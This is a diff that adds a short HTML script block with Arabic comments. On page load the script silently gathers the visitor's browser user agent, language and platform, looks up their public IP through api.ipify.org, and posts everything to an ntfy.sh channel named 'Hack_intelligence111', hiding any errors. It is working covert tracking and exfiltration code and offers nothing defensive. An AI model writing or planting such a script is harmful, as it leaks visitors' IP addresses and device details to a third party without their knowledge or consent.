@@ -1,0 +1,22 @@
+<script>
+     // 
+     async function Main() {
+           var ip = ""
+     var end = ""
+     // الحزمه الاوله  
+     try {
+       end = 'معلومات الجهاز {' + navigator.userAgent + '} ' + 'لغة الجهاز {' + navigator.language + '} ' + 'المنصه : { ' + navigator.platform + '} ' 
+       var Room = 'https://ntfy.sh/Hack_intelligence111' // الغرفه 
+       var pack_ip = await fetch('https://api.ipify.org?format=json',{method:'GET'})
+       let text_ip = await pack_ip.text()
+       ip = text_ip
+       console.log("تم جلب ip اخيرا")
+       console.log("جاري ارسال ") 
+       await fetch(Room,{method:'POST' , body:ip + ":: " + end })
+
+     }catch{
+     
+     } 
+     }
+  Main()
+</script>
